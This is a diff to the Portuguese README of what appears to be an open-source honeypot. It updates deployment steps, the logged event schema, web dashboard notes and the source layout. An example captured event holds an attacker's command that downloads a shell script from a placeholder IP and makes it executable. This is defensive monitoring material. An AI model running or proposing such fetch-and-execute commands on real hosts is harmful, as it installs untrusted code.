@@ -179,9 +179,14 @@ terraform init && terraform apply
 terraform output -raw ansible_inventory > ../../ansible/inventory/hosts.yml
 cd ../../ansible
 ansible-galaxy collection install -r requirements.yml
-ansible-playbook -i inventory/hosts.yml site.yml \
-  -e newrelic_license_key="$NEW_RELIC_LICENSE_KEY" \
-  -e virustotal_api_key="$VT_API_KEY"
+export NEW_RELIC_LICENSE_KEY=...
+ansible-playbook -i inventory/hosts.yml site.yml
+
+# A chave do New Relic vem do ambiente, nunca da linha de comando, onde
+# ficaria no histórico do shell e em cada listagem de `ps`. A chave do
+# VirusTotal é nula por padrão, o que mantém a instalada; para definir uma
+# nova, ponha `virustotal_api_key: ...` num `secrets.yaml` local (ignorado
+# pelo git) e passe `-e @secrets.yaml`.
 
 # 3. Só agora abre as portas do honeypot. Isto abre 22, 23, 80 e 8080: SSH na
 #    22, o honeypot Telnet na 23, e o honeypot HTTP na 80 e na 8080, a porta
@@ -209,12 +214,14 @@ Um objeto JSON por linha, documentado campo a campo em
 ```json
 {"schema_version":1,"event_id":"01JBQ3...","event_type":"ssh.command",
  "timestamp":"2026-11-02T14:31:07.482Z","service":"ssh","sensor":"arapuca-sa-saopaulo-1",
- "src_ip":"203.0.113.45","src_port":51234,"dst_port":22,"session_id":"01JBQ3...",
- "geo":{"country_iso":"CN","country":"China","asn":37963,"as_org":"Alibaba"},
+ "src_ip":"203.0.113.45","src_port":51234,"dst_port":2222,"session_id":"01JBQ3...",
+ "geo":{"country_iso":"CN","country":"China","city":"Hangzhou","asn":37963,
+        "as_org":"Alibaba"},
  "mitre":{"technique_id":"T1105","technique":"Ingress Tool Transfer",
           "tactic":"Command and Control"},
  "command":"cd /tmp; wget http://198.51.100.9/bot.sh; chmod +x bot.sh",
- "seq":4,"since_prev_ms":11,"unknown":false}
+ "command_argv0":"cd","seq":4,"since_prev_ms":11,"response_bytes":214,
+ "stderr_bytes":0,"status":0,"segments":3,"unknown":false}
 ```
 
 ### Dashboards
@@ -259,7 +266,9 @@ ele está em foco. Abaixo dele, quando uma sessão capturada tem o que mostrar,
 um terminal reproduz os comandos de um atacante com os intervalos que ele
 realmente deixou entre eles, que é o `since_prev_ms` que o classificador lê
 para distinguir um bot de uma mão. A prévia do link é `web/og.png`, gerada a
-partir de [`web/card.html`](web/card.html) por `scripts/render_social_card.sh`.
+partir de [`web/card.html`](web/card.html) por `scripts/render_social_card.sh` a cada deploy; a cópia commitada é o
+fallback, atualizado à mão depois de mudar o card:
+`./scripts/render_social_card.sh`.
 
 A pasta [`web/`](web/) é uma página pública que mostra de onde vêm os ataques,
 publicada no GitHub Pages. Ela existe para o honeypot poder ser compartilhado com
@@ -289,9 +298,10 @@ include/arapuca/  src/        cabeçalhos públicos e implementação
   core/                       configuração, eventos, bus, sink JSONL, limites
   enrich/                     GeoIP, mapeamento ATT&CK, classificador
   ssh/                        servidor libssh, shell falso, filesystem virtual
+  telnet/                     servidor Telnet, câmera BusyBox, shell falso
   http/                       painel admin, iscas, registro de requisições
   capture/                    política de endereço, download, quarentena, VirusTotal
-config/                       credenciais, filesystem, regras ATT&CK, iscas
+config/                       credenciais, filesystem, regras ATT&CK, iscas, logins e filesystem Telnet
 deploy/                       Dockerfile, compose, cloud-init, Terraform, Ansible
 tools/                        exportação NerdGraph e geração de relatório
 tests/                        unitários, integração e alvos de fuzzing
